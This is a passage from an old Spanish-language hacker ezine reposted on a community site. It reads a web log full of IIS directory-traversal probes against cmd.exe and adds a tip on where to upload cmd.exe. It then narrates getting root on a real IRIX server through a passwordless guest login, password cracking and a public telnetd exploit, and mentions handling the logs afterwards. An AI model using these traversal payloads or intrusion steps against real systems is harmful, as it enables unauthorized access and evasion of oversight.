+01:28:57 200.28.195.221 GET /imagenes/team.gif 404 
+01:29:02 64.76.19.58 GET /cgi-bin/rguest.exe 404 
+01:29:17 200.47.86.38 GET /index.html 200 
+01:29:18 64.76.19.58 GET /cgi-bin/wguest.exe 404 
+01:29:31 64.76.19.58 GET /scripts/CGImail.exe 404 
+01:29:45 64.76.19.58 GET /scripts/tools/newdsn.exe 404 
+01:29:53 64.76.19.58 GET /scripts/fpcount.exe 404 
+01:30:00 64.76.19.58 GET /cfdocs/expelvel/openfile.cfm 404 
+01:30:03 64.76.19.58 GET /cfdocs/expelval/exprcalc.cfm 404 
+01:30:06 64.76.19.58 GET /cfdocs/expelval/displayopenedfile.cfm 404 
+01:30:11 64.76.19.58 GET /iissamples/exair/howitworks/codebrws.asp 404 
+01:30:21 64.76.19.58 GET /msads/Samples/SELECTOR/showcode.asp 404 
+01:30:26 200.31.59.141 GET /index.html 304 
+01:30:33 200.31.59.141 GET /index.html 304 
+01:31:45 200.31.59.141 GET /index.html 304 
+01:31:45 200.31.59.141 GET /index.html 304 
+01:32:03 200.28.195.221 GET /scripts/../../winnt/system32/cmd.exe 502 
+01:32:09 200.31.59.141 GET /index.html 304 
+01:32:11 200.31.59.141 GET /index.html 304 
+01:33:01 200.31.58.10 GET /scripts/../../winnt/system32/cmd.exe 502 
+01:33:11 200.31.58.10 GET /index.html 200 
+01:34:33 200.31.59.141 GET /index.html 200 
+01:34:33 64.76.155.2 GET /scripts/../../winnt/system32/cmd.exe 200 
+01:35:09 64.76.155.2 GET /scripts/../../winnt/system32/cmd.exe 502 
+01:35:21 200.28.195.221 GET /zerox.htm 404 
+01:35:41 64.76.155.2 GET /scripts/../../winnt/system32/cmd.exe 502 
+01:35:58 200.28.195.221 HEAD /index.html 200 
+01:36:00 200.28.195.221 GET /index.html 200 
+01:36:07 64.76.155.2 GET /scripts/../../winnt/system32/cmd.exe 500 
+01:36:07 64.76.155.2 GET /scripts/../../winnt/system32/cmd.exe 500 
+01:36:07 64.76.155.2 GET /scripts/../../winnt/system32/cmd.exe 500 
+01:36:08 64.76.155.2 GET /scripts/../../winnt/system32/cmd.exe 500 
+
+...
+
+Esto es un pedazo de mi logfile, parece que alguien me anduvo escaniando La linea:
+
+01:34:33 64.76.155.2 GET /scripts/../../winnt/system32/cmd.exe 200
+
+Demuestra que alguien ejecuto un comando, como lo se, porque apunta a cmd.exe y tiene el codigo de respuesta 200 que equivale a OK. A parte de eso no se logea mas, que alguien me corrija si me equivoco.
+
+Si no tienes permiso de escritura en el directorio por donde ejecutas el cmd.exe puedes probar subirlo en C:\winnt\temp .
+
+Y aprovechando, otro root mas...
+
+IRIX
+
+
+Bueno esto fue un hack en conjunto, yo aqui voi a contar como fue que yo personalmente obtuve root.
+
+La verdad es que yo encontre este server porque no conocia los sistemas irix, asi que queria averiguar como eran los logs y todo eso para cachar un poquito, la verdad es que estuve buscando manuales y todo, pero no encontre nada... asi que me puse a buscar un irix y asi llegue a este servidor.
+
+Lo primero que hice cuando lo encontre fue hacerle telnet, luego probe por corazonada el login "guest" y ni siquiera me pidio password (se acuerdan la falla que corregia en mi texto de passwords??) bueno para mas remate el passwd no estaba shadowed, por lo que veia los passwords encriptados, lo que no me ayudo mucho, porque estaban bien elegidos, tuve el john dos dias corriendo y nada, asi que como ademas no habia compilador no podia subirle un exploit local (no encontre en bash) asi que me quedaba una opcion, una falla del mismo demonio de telnet para irix, asi que manos a la obra, entre como guest y ejecute uname -a para irme a la segura, era un IRIX 6.2. Me fui a buscar el exploit, lo compile y me tire...
+
+[ little@.... ]$ ./telnetd xxxx.com.xx -v 62 
+copyright LAST STAGE OF DELIRIUM jul 2000 poland  //lsd-pl.net/ 
+telnetd for irix 6.2 6.3 6.4 6.5 6.5.8 IP:all 
+
+...... 
+
+IRIX 6.2 ... 
+< ahora estoi en una shell, pero que no me muestra el prompt > 
+id 
+UID=0(root) GID=0(sys) 
+< hermoso no? >
+
+aqui ya me fui y nos fuimos.
+
+bueno ahi sabran los que hicimos despues, los logs...
+
+Para los que no conozcan los sistemas irix, yo encontre los logs en /var/adm/ puede que en este caso haya sido una excepcion, pero viendo como estaba la seguridad en el sistema asi debe ser la instalacion por defecto. Ademas el resto estaba linkado en /etc/ asi que fue incluso mas facil pillarlos. No voi a seguir poniendo, ya que algo les queda por experimentar a ustedes, los que siguen son todos hacks remotos. Tambien esta es la unica edicion donde voi a poner la seccion de exploits de esta forma, a partir del proximo seguimos con nuestro estilo.
+
+Para los que todavia estan dedicados a hackear 100%, me gustaria darles un consejo, la verdad es que en un principio, hackear es lo maximo, pero luego con el tiempo te vas dando cuenta que hay hacks que no valen la pena, para que entrar en todas las partes que puedas, solo entra en las que no pudiste, eso es un reto y no hackees si no sabes lo que haces no dañes nada y sobre cambiar las webs, ten respeto, puede que a veces sea justificado, pero mi opinion es que es mucho mas de hacker avisar al administrador del sistema que tiene una falla. Ademas que la mejor manera de demostrar lo que sabes es escribiendo, ayudando gente, creando cosas, no destruyendolas, no necesitas hackear una web para ser respetado, demuestra que sabes haciendo otra cosa. Un ejemplo es Linus Torvalds, el no hackio nada para ser admirado, pero creo algo digno de admiracion, yo personalmente admiro mucho mas a Linus Torvalds que a un tipo que se hackea la nasa.
+
+Saludos
+z0rbas
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+SET 034 0x0A
+Saqueadores Edicion Tecnica
+@eZine • 7 years ago
+SET 029 0x0a
+Saqueadores Edicion Tecnica
+@eZine • 7 years ago
+SET 030 0x0a
+Saqueadores Edicion Tecnica
+@eZine • 7 years ago
+SET 031 0x0A
+Saqueadores Edicion Tecnica
+@eZine • 7 years ago
+SET 032 0x0A
+Saqueadores Edicion Tecnica
+@eZine • 7 years ago
+SET 033 0X0A
+Saqueadores Edicion Tecnica
+@eZine • 7 years ago
+SET 037 0x0A
+Saqueadores Edicion Tecnica
+@eZine • 7 years ago
+NoCooking issue 0x00 article 0x0A
+NoCooking
+@eZine • 6 years ago
+SET 038 0x0A
+Saqueadores Edicion Tecnica
+@eZine • 7 years ago
+SET 028 0x0A
+Saqueadores Edicion Tecnica
+@eZine • 7 years ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 12 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 12 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 12 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 18 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
